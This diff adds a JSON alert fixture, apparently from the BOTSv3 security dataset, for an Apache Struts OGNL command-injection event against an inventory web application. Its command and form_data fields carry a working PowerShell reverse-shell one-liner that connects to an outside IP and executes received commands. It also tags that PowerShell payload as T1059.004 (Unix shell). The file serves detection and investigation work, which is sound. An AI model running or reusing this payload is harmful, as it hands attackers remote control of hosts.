@@ -1,0 +1,62 @@
+{
+  "alert_id": "botsv3-command_injection-b3-cmdline-payload",
+  "family": "command_injection",
+  "host": "WEB01",
+  "source_ip": "192.168.8.103",
+  "time_start": "2018-08-20T11:12:53.223Z",
+  "time_end": "2018-08-20T11:12:53.223Z",
+  "n_matched_events": 1,
+  "signature": "Apache Struts OGNL command injection",
+  "matched_events": [
+    {
+      "event_id": "a8f9d974a17ce2cfdaaef5c7915d691fcdc807549309cfcda4db634cec4c7f75",
+      "timestamp": "2018-08-20T11:12:53.223Z",
+      "index": "botsv3",
+      "source": "stream:http",
+      "sourcetype": "stream:http",
+      "host": "hoth",
+      "source_ip": "192.168.8.103",
+      "destination_ip": "192.168.9.30",
+      "source_port": 65310,
+      "destination_port": 8080,
+      "username": null,
+      "http_method": "POST",
+      "url": "192.168.9.30:8080/frothlyinventory/integration/saveGangster.action",
+      "uri_path": "/frothlyinventory/integration/saveGangster.action",
+      "status_code": 200,
+      "command": "powershell -nop -w hidden -c \"$c=New-Object Net.Sockets.TCPClient('45.77.53.176',8088);$s=$c.GetStream();[byte[]]$b=0..65535|%{0};while(($i=$s.Read($b,0,$b.Length)) -ne 0){$d=(New-Object Text.ASCIIEncoding).GetString($b,0,$i);$r=(iex $d 2>&1|Out-String);$s.Write(([text.encoding]::ASCII).GetBytes($r),0,$r.Length)}\"",
+      "process": null,
+      "parent_process": null,
+      "signature": "Apache Struts OGNL command injection",
+      "attack_category": "command_injection",
+      "mitre_techniques": [
+        "T1190",
+        "T1059.004"
+      ],
+      "tactics": [
+        "initial-access",
+        "execution"
+      ],
+      "severity": "critical",
+      "event_message": "{\"endtime\": \"2018-08-20T11:12:53.223000Z\", \"timestamp\": \"2018-08-20T11:12:53.223000Z\", \"src_ip\": \"192.168.8.103\", \"src_port\": 65310, \"dest_ip\": \"192.168.9.30\", \"dest_port\": 8080, \"transport\": \"tcp\", \"http_method\": \"POST\", \"uri_path\": \"/frothlyinventory/integration/saveGangster.action\", \"http_comment\": \"HTTP/1.1 200 OK\", \"form_data\": \"powershell -nop -w hidden -c \\\"$c=New-Object Net.Sockets.TCPClient('45.77.53.176',8088);$s=$c.GetStream();[byte[]]$b=0..65535|%{0};while(($i=$s.Read($b,0,$b.Length)) -ne 0){$d=(New-Object Text.ASCIIEncoding).GetString($b,0,$i);$r=(iex $d 2>&1|Out-String);$s.Write(([text.encoding]::ASCII).GetBytes($r),0,$r.Length)}\\\"\"}"
+    }
+  ],
+  "investigation_scope": {
+    "time_start": "2018-08-20T11:12:53.223Z",
+    "time_end": "2018-08-20T11:12:53.223Z",
+    "hosts": [
+      "WEB01",
+      "hoth"
+    ],
+    "source_ips": [
+      "192.168.8.103"
+    ],
+    "sourcetypes": [
+      "XmlWinEventLog:Microsoft-Windows-Sysmon/Operational",
+      "stream:http"
+    ],
+    "n_events": 1,
+    "window_rule": "min(matched_ts)-30min .. max(matched_ts)+30min (Stage A default)",
+    "coverage_means": "Fixture treats this exported detection set as complete for the listed sourcetypes/hosts/IPs in the printed window. Not a Splunk ingestion certificate."
+  }
+}
